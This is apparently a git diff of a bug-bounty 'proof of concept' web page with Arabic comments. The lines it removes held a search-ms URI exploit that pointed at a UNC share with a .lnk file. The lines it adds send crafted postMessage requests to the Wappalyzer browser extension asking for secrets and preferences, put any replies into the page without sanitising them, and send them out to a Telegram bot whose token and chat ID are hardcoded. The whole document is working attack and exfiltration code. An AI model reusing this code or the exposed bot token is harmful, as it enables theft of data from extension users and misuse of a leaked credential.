@@ -1,16 +1,53 @@
 <!DOCTYPE html>
 <html>
+<head>
+    <title>Advanced Security Research - PoC</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; }
+        .critical { color: red; font-weight: bold; animation: blink 1s infinite; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+    </style>
+</head>
 <body>
-    <h1>Security Research - Bounty PoC</h1>
-    <p>جاري فحص سلامة النظام...</p>
+    <h2>[!!!] Extention Data Leakage Lab [!!!]</h2>
+    <div id="output">جاري فحص صلاحيات الإضافة...</div>
 
     <script>
-        // هنا إحنا بننادي على الملف اللي إحنا لسه عاملينه شير
-        const local_path = "\\\\127.0.0.1\\Share\\exploit.lnk";
-        const payload = "search-ms:query=Bounty&subquery=" + encodeURIComponent(local_path);
+        const output = document.getElementById('output');
 
-        console.log("🚀 Triggering PoC...");
-        window.location.href = payload;
+        // دالة لإرسال البيانات للبوت بتاعك (للتجربة الشخصية فقط)
+        async function sendToTelegram(data) {
+            const token = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const chatId = "468714664";
+            const text = encodeURIComponent("🚨 تم سحب بيانات من الإضافة:\n" + JSON.stringify(data, null, 2));
+            try {
+                await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${text}`);
+            } catch(e) { console.error("Telegram error:", e); }
+        }
+
+        // محاولة سحب الـ Metadata والتقنيات (Information Disclosure)
+        function triggerLeak() {
+            const payloads = [
+                { action: "extract", data: "all_secrets" },
+                { action: "get_preferences", data: "*" },
+                { action: "analyze", url: window.location.href }
+            ];
+
+            payloads.forEach(p => {
+                window.postMessage({ wappalyzer: p }, "*");
+            });
+        }
+
+        window.addEventListener("message", (event) => {
+            if (event.data && event.data.wappalyzer) {
+                output.innerHTML += `<p class="critical">> تم رصد رد مسرب: ${JSON.stringify(event.data.wappalyzer)}</p>`;
+                
+                // إرسال النتيجة لتليجرام عشان تشوفها على موبايلك
+                sendToTelegram(event.data.wappalyzer);
+            }
+        });
+
+        triggerLeak();
     </script>
 </body>
 </html>
